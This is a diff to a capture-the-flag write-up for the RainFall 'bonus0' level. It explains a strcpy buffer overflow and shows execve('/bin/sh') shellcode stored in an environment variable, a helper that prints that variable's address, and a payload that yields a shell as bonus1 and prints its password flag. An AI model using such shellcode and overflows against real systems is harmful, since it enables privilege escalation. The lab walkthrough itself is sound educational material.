@@ -13,12 +13,15 @@ total 8
 -rwsr-s---+ 1 bonus1 users 5566 Mar  6  2016 bonus0
 ```
 
-When executing, it waits for input.
+When executing, it waits for input twice and then prints it.
 
 ```shell
-bonus0@RainFall:~$ ./bonus0 
- - 
-
+bonus0@RainFall:~$ ./bonus0
+ -
+AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+ -
+BBBBB
+AAAAAAAAAAAAAAAAAAAABBBBB BBBBB
 ```
 
 Copying it over and decompiling.
@@ -97,4 +100,65 @@ undefined4 main(void)
 }
 ```
 
-There are three functions: ``main()``, ``p()`` and ``pp()``. The latter uses ``strcpy()`` which is vulnerable to buffer overflows.
+There are three functions: ``main()``, ``p()`` and ``pp()``. The latter uses ``strcpy()`` which is vulnerable to buffer overflows. The buffer of the first input is 4096, but only the first 20 bytes are being copied over. The second buffer, which we can overflow, only takes 20 bytes. As the buffer is rather small, we can't provide our shellcode in there. Instead we can use the environment. 
+
+```shell
+bonus0@RainFall:~$ export A=$(python -c "print '\x31\xc0\x99\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x50\x53\x89\xe1\xb0\x0b\xcd\x80'")
+bonus0@RainFall:~$ env
+A=1��Ph//shh/bin��PS��
+[...]
+```
+
+After exporting our shellcode, we can use a program to figure out its location in memory.
+
+```C
+#include <stdio.h>
+
+int main(int argc, char *argv[])
+{
+  int j;
+  printf("Argument vector:\n");
+  for (j = 0; ; j++) {
+    if (argv[j] == NULL) break;
+    printf("%2d: %p %s\n", j, argv[j], argv[j]);
+  }
+  printf("Environment vector:\n");
+  for (j++; ; j++) {
+    if (argv[j] == NULL) break;
+    printf("%2d: %p %s\n", j, argv[j], argv[j]);
+  }
+  return 0;
+}
+```
+
+We can compile and run it in ``/tmp``.
+
+```shell
+bonus0@RainFall:/tmp$ gcc env_addr.c
+bonus0@RainFall:/tmp$ ./a.out
+Argument vector:
+ 0: 0xbffff8c9 ./a.out
+Environment vector:
+ 2: 0xbffff8d1 A=1��Ph//shh/bin��PS��
+[...]
+```
+
+With this we have our exploit and only need to figure out how to call it. Therefore we need to find the offset of the ``EIP``. By utilising a pattern generator with **GDB** this becomes easier. [[1]](https://wiremask.eu/tools/buffer-overflow-pattern-generator/)
+
+Now that we know the offset is 9, we can build our payload
+
+``python -c "print 'A'*4095 + '\n' + 'Aa0Aa1Aa2\x24\xfe\xff\xbfa4Aa5Aa'" > /tmp/file``
+
+and run it:
+
+```shell
+bonus0@RainFall:~$ python -c "print 'A'*4095 + '\n' + 'Aa0Aa1Aa2\xd3\xf8\xff\xbfa4Aa5Aa'" > /tmp/file
+bonus0@RainFall:~$ cat /tmp/file - | ./bonus0
+ -
+ -
+AAAAAAAAAAAAAAAAAAAAAa0Aa1Aa2����a4Aa5Aa�� Aa0Aa1Aa2����a4Aa5Aa��
+whoami
+bonus1
+cat /home/user/bonus1/.pass
+cd1f77a585965341c37a1774a1d1686326e1fc53aaa5459c840409d4d06523c9
+```
